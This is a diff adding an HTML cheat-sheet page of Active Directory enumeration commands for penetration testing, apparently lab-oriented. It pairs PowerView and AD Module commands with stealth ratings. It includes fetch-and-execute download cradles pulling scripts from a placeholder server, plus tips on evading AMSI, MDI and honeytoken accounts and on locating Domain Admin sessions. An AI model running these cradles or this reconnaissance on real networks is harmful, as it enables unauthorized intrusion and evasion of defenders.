@@ -1,0 +1,1337 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Enumeration | AD notes</title>
+<meta name="description" content="Learn everything about the domain: users, computers, ACLs, GPOs and trusts, with PowerView and the AD Module side by side.">
+<link rel="alternate" hreflang="ar" href="../AD-Enumeration-Cheatsheet.html">
+<meta property="og:type" content="website">
+<meta property="og:title" content="Enumeration | AD notes">
+<meta property="og:description" content="Learn everything about the domain: users, computers, ACLs, GPOs and trusts, with PowerView and the AD Module side by side.">
+<meta property="og:url" content="https://f0xk3y.github.io/AD-Notes/en/AD-Enumeration-Cheatsheet.html">
+<meta property="og:image" content="https://f0xk3y.github.io/AD-Notes/docs/share.png">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="icon" href="../assets/icon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="../assets/site.css">
+<script>try{var t=localStorage.getItem('theme');if(t)document.documentElement.dataset.theme=t}catch(e){}</script>
+</head>
+<body class="note" data-base="../" data-ui="{&quot;lang&quot;:&quot;en&quot;,&quot;copied&quot;:&quot;Copied&quot;,&quot;copyFail&quot;:&quot;Copy by hand&quot;,&quot;none&quot;:&quot;No results for “{q}”. Try a shorter word or the technique’s name.&quot;,&quot;other&quot;:&quot;Search the Arabic version&quot;,&quot;count&quot;:&quot;{n} results&quot;,&quot;first&quot;:&quot;First {m} of {n} results&quot;,&quot;fail&quot;:&quot;The search file did not load. Check that the assets folder is next to the pages.&quot;}">
+<svg class="sprite" aria-hidden="true"><symbol id="i-git" viewBox="0 0 16 16"><path fill="currentColor" d="M8 0a8 8 0 0 0-2.53 15.59c.4.07.55-.17.55-.38l-.01-1.49c-2.01.37-2.53-.49-2.69-.94-.09-.23-.48-.94-.82-1.13-.28-.15-.68-.52-.01-.53.63-.01 1.08.58 1.23.82.72 1.21 1.87.87 2.33.66.07-.52.28-.87.51-1.07-1.78-.2-3.64-.89-3.64-3.95 0-.87.31-1.59.82-2.15-.08-.2-.36-1.02.08-2.12 0 0 .67-.21 2.2.82a7.6 7.6 0 0 1 4 0c1.53-1.04 2.2-.82 2.2-.82.44 1.1.16 1.92.08 2.12.51.56.82 1.27.82 2.15 0 3.07-1.87 3.75-3.65 3.95.29.25.54.73.54 1.48l-.01 2.2c0 .21.15.46.55.38A8 8 0 0 0 8 0Z"/></symbol>
+<symbol id="i-search" viewBox="0 0 20 20"><path fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" d="M13.5 13.5 18 18M8.5 15a6.5 6.5 0 1 0 0-13 6.5 6.5 0 0 0 0 13Z"/></symbol>
+<symbol id="i-menu" viewBox="0 0 20 20"><path fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" d="M2 5h16M2 10h16M2 15h16"/></symbol>
+<symbol id="i-theme" viewBox="0 0 20 20"><circle cx="10" cy="10" r="7" fill="none" stroke="currentColor" stroke-width="2"/><path fill="currentColor" d="M10 3a7 7 0 0 1 0 14Z"/></symbol></svg>
+<a class="skip" href="#main">Skip to content</a>
+<header class="bar">
+<button type="button" class="ib menu" aria-expanded="false" aria-controls="nav"><svg aria-hidden="true"><use href="#i-menu"/></svg><span>Contents</span></button>
+<a class="brand" href="index.html">AD notes</a>
+<button type="button" class="ib find" aria-haspopup="dialog"><svg aria-hidden="true"><use href="#i-search"/></svg><span>Search the notes</span><kbd>/</kbd></button>
+<button type="button" class="ib theme" aria-label="Switch between light and dark" title="Switch between light and dark"><svg aria-hidden="true"><use href="#i-theme"/></svg></button>
+<a class="lang" href="../AD-Enumeration-Cheatsheet.html" lang="ar" hreflang="ar">العربية</a>
+</header>
+<div class="layout">
+<nav id="nav" aria-label="Notes and sections"><ol class="path"><li class="band b1"><span class="held">You have a normal user</span><ol><li class="cur"><a class="stop" href="AD-Enumeration-Cheatsheet.html" aria-current="page" dir="ltr">Enumeration</a><ol class="toc"><li><a href="#AD-Enumeration-Cheatsheet-s2">OPSEC rating key</a></li><li><a href="#AD-Enumeration-Cheatsheet-s3">1. Loading tools</a><ol><li><a href="#AD-Enumeration-Cheatsheet-s4">PowerView</a></li><li><a href="#AD-Enumeration-Cheatsheet-s5">AD Module</a></li><li><a href="#AD-Enumeration-Cheatsheet-s6">Loading in memory (Download Cradles)</a></li></ol></li><li><a href="#AD-Enumeration-Cheatsheet-s7">2. PowerView ⇄ AD Module</a><ol><li><a href="#AD-Enumeration-Cheatsheet-s8">Domain Enumeration</a></li><li><a href="#AD-Enumeration-Cheatsheet-s13">Users Enumeration</a></li><li><a href="#AD-Enumeration-Cheatsheet-s21">Computer Enumeration</a></li><li><a href="#AD-Enumeration-Cheatsheet-s24">Groups &amp; Members Enumeration</a></li><li><a href="#AD-Enumeration-Cheatsheet-s29">Shares Enumeration</a></li><li><a href="#AD-Enumeration-Cheatsheet-s31">OU &amp; GPO Enumeration</a></li><li><a href="#AD-Enumeration-Cheatsheet-s42">ACLs Enumeration</a></li><li><a href="#AD-Enumeration-Cheatsheet-s54">Hunting (Local Admin &amp; Sessions)</a></li><li><a href="#AD-Enumeration-Cheatsheet-s55">Forest &amp; Trust Enumeration</a></li></ol></li><li><a href="#AD-Enumeration-Cheatsheet-s62">3. Other tools</a><ol><li><a href="#AD-Enumeration-Cheatsheet-s63">Invoke-SessionHunter</a></li><li><a href="#AD-Enumeration-Cheatsheet-s64">Find-PSRemotingLocalAdminAccess / Find-WMILocalAdminAccess</a></li><li><a href="#AD-Enumeration-Cheatsheet-s65">SharpView</a></li><li><a href="#AD-Enumeration-Cheatsheet-s66">SharpHound + BloodHound</a></li><li><a href="#AD-Enumeration-Cheatsheet-s67">SharpADWS</a></li><li><a href="#AD-Enumeration-Cheatsheet-s68">ADSearch</a></li><li><a href="#AD-Enumeration-Cheatsheet-s69">StandIn</a></li></ol></li><li><a href="#AD-Enumeration-Cheatsheet-s70">4. The quietest way (Most OPSEC Playbook)</a><ol><li><a href="#AD-Enumeration-Cheatsheet-s71">Which tool is quieter?</a></li><li><a href="#AD-Enumeration-Cheatsheet-s72">General OPSEC rules (apply them to every command)</a></li><li><a href="#AD-Enumeration-Cheatsheet-s73">AD Module – everything in the quietest way</a></li><li><a href="#AD-Enumeration-Cheatsheet-s83">SOAPHound – BloodHound data over ADWS</a></li><li><a href="#AD-Enumeration-Cheatsheet-s84">[adsisearcher] – without any tool</a></li></ol></li><li><a href="#AD-Enumeration-Cheatsheet-s88">5. Enumeration map for each attack (Attack-Specific Enumeration)</a><ol><li><a href="#AD-Enumeration-Cheatsheet-s89">The complete table</a></li></ol></li><li><a href="#AD-Enumeration-Cheatsheet-s108">Quick Recon script (All-in-one)</a></li></ol></li><li><a class="stop" href="Windows-Local-PrivEsc.html" dir="ltr">Windows Local PrivEsc</a></li><li><a class="stop" href="AD-Privilege-Escalation.html" dir="ltr">AD Privilege Escalation</a></li></ol></li><li class="band b2"><span class="held">You are admin on a machine</span><ol><li><a class="stop" href="AD-Lateral-Movement.html" dir="ltr">Lateral Movement</a></li><li><a class="stop" href="AD-Credential-Dumping.html" dir="ltr">Credential Dumping</a></li><li><a class="stop" href="AD-Kerberos-Delegation.html" dir="ltr">Kerberos Delegation</a></li></ol></li><li class="band b3"><span class="held">You are Domain Admin</span><ol><li><a class="stop" href="AD-Domain-Persistence.html" dir="ltr">Domain Persistence</a></li><li><a class="stop" href="AD-Trusts-Cross-Forest.html" dir="ltr">Trusts and Cross-Forest</a></li></ol></li><li class="band b0"><span class="held">At any stage</span><ol><li><a class="stop" href="AD-Operational-Tips.html" dir="ltr">Operational Tips</a></li></ol></li></ol></nav>
+<main id="main" tabindex="-1"><article class="prose">
+<h1 id="AD-Enumeration-Cheatsheet-s1">Active Directory Enumeration – Cheat Sheet</h1>
+<p class="need b1"><span>Where you start:</span> You have a normal user</p>
+
+<blockquote>
+<p class="k k-intro">A reference for Active Directory enumeration commands. Organized by tool: <strong>PowerView ⇄ AD Module</strong> side by side, followed by <strong>other tools</strong>. Every command comes with an explanation and an <strong>OPSEC</strong> rating.</p>
+<p class="k k-warn">For use in labs and authorized tests only.</p>
+</blockquote>
+<h3 id="AD-Enumeration-Cheatsheet-s2">OPSEC rating key <a class="anchor" href="#AD-Enumeration-Cheatsheet-s2" aria-label="Link to this section">#</a></h3>
+<ul>
+<li><span class="sig low" role="img" aria-label="Quiet"></span> <strong>Low</strong> – an ordinary LDAP / ADWS query, close to normal administration traffic.</li>
+<li><span class="sig med" role="img" aria-label="Medium"></span> <strong>Medium</strong> – a broad query or one on sensitive objects (Domain Admins, ACLs, SPNs); may be logged in MDI or a SIEM.</li>
+<li><span class="sig high" role="img" aria-label="Loud"></span> <strong>High</strong> – touches many machines (SMB / RPC / WMI) or makes a change; usually detected (MDI, EDR, Event Logs).</li>
+</ul>
+<blockquote>
+<p class="k k-tip"><strong>The general OPSEC difference between the two tools:</strong></p>
+<ul>
+<li><strong>PowerView</strong> is a very well-known PowerShell script → AMSI and Defender recognize its signature, and all its commands are recorded in <strong>Script Block Logging (Event 4104)</strong>. It talks to the DC over <strong>LDAP (389)</strong>.</li>
+<li><strong>AD Module</strong> is a DLL signed by Microsoft (<code>Microsoft.ActiveDirectory.Management.dll</code>) → it is not flagged as malware, and its traffic goes to <strong>ADWS (9389)</strong> like normal administration tools. Its drawback is that it has no hunting commands (sessions / local admin / shares).</li>
+</ul>
+</blockquote>
+<h2 id="AD-Enumeration-Cheatsheet-s3"><span class="num">1.</span> Loading tools <a class="anchor" href="#AD-Enumeration-Cheatsheet-s3" aria-label="Link to this section">#</a></h2>
+<h3 id="AD-Enumeration-Cheatsheet-s4">PowerView <a class="anchor" href="#AD-Enumeration-Cheatsheet-s4" aria-label="Link to this section">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/PowerShellMafia/PowerSploit/blob/dev/Recon/PowerView.ps1"><svg aria-hidden="true"><use href="#i-git"/></svg>PowerShellMafia/PowerSploit</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>. C:\AD\Tools\PowerView.ps1</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> Dot sourcing (the leading dot) runs the script inside the current session, so all its functions stay available.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig high" role="img" aria-label="Loud"></span> A file on disk + a known signature → Defender usually catches it.</p>
+<h3 id="AD-Enumeration-Cheatsheet-s5">AD Module <a class="anchor" href="#AD-Enumeration-Cheatsheet-s5" aria-label="Link to this section">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/samratashok/ADModule"><svg aria-hidden="true"><use href="#i-git"/></svg>samratashok/ADModule</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Import-Module C:\AD\Tools\ADModule-master\Microsoft.ActiveDirectory.Management.dll
+Import-Module C:\AD\Tools\ADModule-master\ActiveDirectory\ActiveDirectory.psd1</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> It imports the official Active Directory Module without RSAT being installed on the machine.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> A DLL signed by Microsoft, not flagged as malware.</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Get-Command -Module &lt;modulename&gt;</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> It lists every command in a given module.</p>
+<h3 id="AD-Enumeration-Cheatsheet-s6">Loading in memory (Download Cradles) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s6" aria-label="Link to this section">#</a></h3>
+<blockquote>
+<p class="k k-tip">All of these methods download the script from an HTTP server and run it in memory without writing it to disk. Change <code>&lt;IP&gt;</code> and <code>&lt;PORT&gt;</code>.</p>
+<p class="k k-opsec"><strong>OPSEC for all of them:</strong> <span class="sig med" role="img" aria-label="Medium"></span> They leave no file on disk, but <strong>AMSI scans the content before execution</strong> and Script Block Logging records it, so PowerView is still caught if protection is running.</p>
+</blockquote>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>iex (New-Object Net.WebClient).DownloadString('http://&lt;IP&gt;/PowerView.ps1')</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> <code>Net.WebClient</code> downloads the script as a string and <code>iex</code> runs it. The best known, and therefore the most monitored.</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>$ie=New-Object -ComObject InternetExplorer.Application;$ie.visible=$False;$ie.navigate('http://&lt;IP&gt;:&lt;PORT&gt;/powerview.ps1');sleep 5;$response=$ie.Document.body.innerHTML;$ie.quit();iex $response</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> It opens a hidden Internet Explorer, goes to the link, waits 5 seconds, takes the content and runs it. The request comes from <code>iexplore.exe</code>, not <code>powershell.exe</code>, so it may pass a proxy that only allows the browser.</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>$h=New-Object -ComObject Msxml2.XMLHTTP;$h.open('GET','http://&lt;IP&gt;:&lt;PORT&gt;/script.ps1',$false);$h.send();iex $h.responseText</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> The XMLHTTP COM object performs a GET (<code>$false</code> = synchronous) and <code>responseText</code> is executed. It uses the system&#39;s proxy settings.</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>$wr = [System.NET.WebRequest]::Create(&quot;http://&lt;IP&gt;:&lt;PORT&gt;/script.ps1&quot;);$r = $wr.GetResponse();IEX ([System.IO.StreamReader]($r.GetResponseStream())).ReadToEnd()</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> A request with the <code>WebRequest</code> class, which reads the whole response stream with <code>StreamReader</code> and runs it.</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>iex (iwr &quot;http://&lt;IP&gt;/PowerView.ps1&quot; -UseBasicParsing).Content</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> <code>iwr</code> = <code>Invoke-WebRequest</code> (PowerShell v3+). ⚠️ You cannot use <code>iex</code> on a <code>.psd1</code> file (that is a manifest, not code). Use it with <code>.ps1</code> only.</p>
+<h2 id="AD-Enumeration-Cheatsheet-s7"><span class="num">2.</span> PowerView ⇄ AD Module <a class="anchor" href="#AD-Enumeration-Cheatsheet-s7" aria-label="Link to this section">#</a></h2>
+<blockquote>
+<p class="k k-tip">For every command: <strong>PowerView</strong> first, then the matching <strong>AD Module</strong> command. If there is no equivalent it is marked ❌.
+The old (<code>Get-Net*</code>) and new (<code>Get-Domain*</code>) PowerView names both work in the dev version.</p>
+</blockquote>
+<h3 id="AD-Enumeration-Cheatsheet-s8">Domain Enumeration <a class="anchor" href="#AD-Enumeration-Cheatsheet-s8" aria-label="Link to this section">#</a></h3>
+<h4 id="AD-Enumeration-Cheatsheet-s9">Domain information <a class="anchor" href="#AD-Enumeration-Cheatsheet-s9" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-NetDomain                     <span class="c"> # <bdi dir="ltr">or Get-Domain</bdi></span>
+Get-NetDomain -Domain &lt;domain&gt;    <span class="c"> # <bdi dir="ltr">another domain</bdi></span>
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADDomain
+Get-ADDomain -Identity &lt;domain&gt;</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> The domain name, the forest, the DCs, the PDC, and the parent/child domains.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s10">Domain SID <a class="anchor" href="#AD-Enumeration-Cheatsheet-s10" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainSID
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+(Get-ADDomain).DomainSID</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> The domain SID, important for Golden Ticket and SID History.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s11">Domain Policy <a class="anchor" href="#AD-Enumeration-Cheatsheet-s11" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainPolicy
+(Get-DomainPolicy).&quot;SystemAccess&quot;     <span class="c"> # <bdi dir="ltr">Password policy</bdi></span>
+(Get-DomainPolicy).&quot;KerberosPolicy&quot;   <span class="c"> # <bdi dir="ltr">Kerberos policy</bdi></span>
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADDefaultDomainPasswordPolicy
+Get-ADFineGrainedPasswordPolicy -Filter *</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> The password policy (length, lockout) and the Kerberos policy (ticket lifetimes). You must know it before any Password Spraying. The AD Module has no Kerberos policy but does return Fine-Grained policies.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> (PowerView reads the <code>GptTmpl.inf</code> file from SYSVOL)</p>
+<h4 id="AD-Enumeration-Cheatsheet-s12">Domain Controllers <a class="anchor" href="#AD-Enumeration-Cheatsheet-s12" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainController
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADDomainController -Filter *</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> The DC names, IPs and operating system.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span></p>
+<h3 id="AD-Enumeration-Cheatsheet-s13">Users Enumeration <a class="anchor" href="#AD-Enumeration-Cheatsheet-s13" aria-label="Link to this section">#</a></h3>
+<h4 id="AD-Enumeration-Cheatsheet-s14">All users <a class="anchor" href="#AD-Enumeration-Cheatsheet-s14" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainUser
+Get-DomainUser | select samaccountname,description,pwdlastset,logoncount
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADUser -Filter * -Properties *
+Get-ADUser -Filter * -Properties * | select samaccountname,description,pwdlastset,logoncount</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> All domain users. A low <code>logoncount</code> or a very old <code>pwdlastset</code> may mean a <strong>Decoy / Honeytoken account</strong>: stay away from it.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig med" role="img" aria-label="Medium"></span> Pulling all users with all properties is a large query, and MDI has a detection for &quot;Account enumeration reconnaissance (LDAP)&quot;.</p>
+<h4 id="AD-Enumeration-Cheatsheet-s15">Privileged users (AdminCount) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s15" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-NetUser -AdminCount
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADUser -Filter 'adminCount -eq 1' -Properties adminCount</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> Users with <code>adminCount=1</code>, meaning they are (now or in the past) members of privileged groups. High-value targets.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s16">The current user&#39;s groups <a class="anchor" href="#AD-Enumeration-Cheatsheet-s16" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainUser -Identity &quot;$env:username&quot; | select memberof
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADPrincipalGroupMembership -Identity $env:username | select name</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> The groups the current user is a direct member of.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s17">Searching the Description <a class="anchor" href="#AD-Enumeration-Cheatsheet-s17" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainUser -LDAPFilter &quot;Description=*built*&quot; | Select name,Description
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADUser -Filter 'Description -like &quot;*built*&quot;' -Properties Description | select name,Description</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> Admins sometimes write passwords in the Description. Try <code>*pass*</code> and <code>*pwd*</code>.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s18">SID History <a class="anchor" href="#AD-Enumeration-Cheatsheet-s18" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-NetUser -LDAPFilter '(sidHistory=*)'
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADUser -LDAPFilter '(sidHistory=*)' -Properties sidHistory</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> Users with <code>sidHistory</code>: they may have hidden privileges from another domain.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s19">Users logged on to a machine <a class="anchor" href="#AD-Enumeration-Cheatsheet-s19" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-NetLoggedon -ComputerName &lt;servername&gt;
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+❌ no equivalent (this is an RPC query to the machine itself, not LDAP)</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> Who is logged on to a given machine right now. <strong>Needs Local Admin on the target machine.</strong></p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig high" role="img" aria-label="Loud"></span> Uses <code>NetWkstaUserEnum</code> (RPC) directly on the machine.</p>
+<h4 id="AD-Enumeration-Cheatsheet-s20">Users through WMIC (native to Windows) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s20" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>WMIC.exe useraccount get name,sid</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> A built-in Windows command that lists accounts and SIDs. ⚠️ WMIC was removed in recent versions of Windows 11.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> / <span class="sig med" role="img" aria-label="Medium"></span> (EDRs monitor <code>wmic.exe</code> as a LOLBin)</p>
+<h3 id="AD-Enumeration-Cheatsheet-s21">Computer Enumeration <a class="anchor" href="#AD-Enumeration-Cheatsheet-s21" aria-label="Link to this section">#</a></h3>
+<h4 id="AD-Enumeration-Cheatsheet-s22">All computers <a class="anchor" href="#AD-Enumeration-Cheatsheet-s22" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainComputer | select dnshostname,operatingsystem
+Get-DomainComputer -Ping           <span class="c"> # <bdi dir="ltr">running machines only</bdi></span>
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADComputer -Filter * -Properties DNSHostName,OperatingSystem | select DNSHostName,OperatingSystem</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> All the machines in the domain. <code>-Ping</code> sends a ping to each one.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> for the normal query, <span class="sig high" role="img" aria-label="Loud"></span> with <code>-Ping</code> (traffic to every machine).</p>
+<h4 id="AD-Enumeration-Cheatsheet-s23">Where the Domain Admins are (Sessions) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s23" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Find-DomainUserLocation                <span class="c"> # <bdi dir="ltr">machines with a Domain Admin session</bdi></span>
+Find-DomainUserLocation -CheckAccess   <span class="c"> # <bdi dir="ltr">+ whether you are Local Admin on them</bdi></span>
+Find-DomainUserLocation -Stealth       <span class="c"> # <bdi dir="ltr">File Servers and DFS only</bdi></span>
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+❌ no equivalent</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong></p>
+<ul>
+<li>The first one: looks for machines where a Domain Admin is logged in (you can specify a user with <code>-UserIdentity</code> or a group with <code>-UserGroupIdentity</code>).</li>
+<li><code>-CheckAccess</code>: also checks whether you are Local Admin on them → if so, you go in and pull the admin&#39;s credentials.</li>
+<li><code>-Stealth</code>: focuses on File Servers only (quieter).</li>
+</ul>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig high" role="img" aria-label="Loud"></span> It performs <code>NetSessionEnum</code> / <code>NetWkstaUserEnum</code> on many machines, which MDI detects as &quot;User and IP address reconnaissance (SMB)&quot;. <code>-Stealth</code> is <span class="sig med" role="img" aria-label="Medium"></span>.</p>
+<h3 id="AD-Enumeration-Cheatsheet-s24">Groups &amp; Members Enumeration <a class="anchor" href="#AD-Enumeration-Cheatsheet-s24" aria-label="Link to this section">#</a></h3>
+<h4 id="AD-Enumeration-Cheatsheet-s25">All groups <a class="anchor" href="#AD-Enumeration-Cheatsheet-s25" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainGroup | select name
+Get-DomainGroup *Admin*
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADGroup -Filter * | select name
+Get-ADGroup -Filter 'Name -like &quot;*admin*&quot;' | select name</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> All groups, or those with Admin in the name.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s26">A user&#39;s groups (direct and nested) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s26" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainGroup -MemberIdentity &quot;$env:username&quot; | select name
+
+<span class="c"># <bdi dir="ltr">AD Module – direct</bdi></span>
+Get-ADPrincipalGroupMembership -Identity $env:username | select name
+
+<span class="c"># <bdi dir="ltr">AD Module – nested (Recursive)</bdi></span>
+function Get-ADPrincipalGroupMembershipRecursive ($SamAccountName)
+{
+    $groups = @(Get-ADPrincipalGroupMembership -Identity $SamAccountName -ResourceContextServer techsys.corp | select -ExpandProperty distinguishedname)
+    $groups
+    if ($groups.count -gt 0)
+    {
+        foreach ($group in $groups)
+        {
+            Get-ADPrincipalGroupMembershipRecursive $group
+        }
+    }
+}
+Get-ADPrincipalGroupMembershipRecursive 'studentuserX'</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> The function gets the user&#39;s groups and calls itself on each group to reach nested groups → you learn <strong>all</strong> your effective privileges. Change <code>techsys.corp</code> to your domain.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s27">Members of a group <a class="anchor" href="#AD-Enumeration-Cheatsheet-s27" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-NetGroupMember 'Domain Admins' -Recurse         <span class="c"> # <bdi dir="ltr">or Get-DomainGroupMember -Identity 'Domain Admins' -Recurse</bdi></span>
+Get-NetGroupMember 'Administrators' -Recurse
+Get-NetGroupMember 'Remote Desktop Users' -Recurse
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADGroupMember -Identity 'Domain Admins' -Recursive
+Get-ADGroupMember -Identity 'Administrators' -Recursive
+Get-ADGroupMember -Identity 'Remote Desktop Users' -Recursive</code></pre></div>
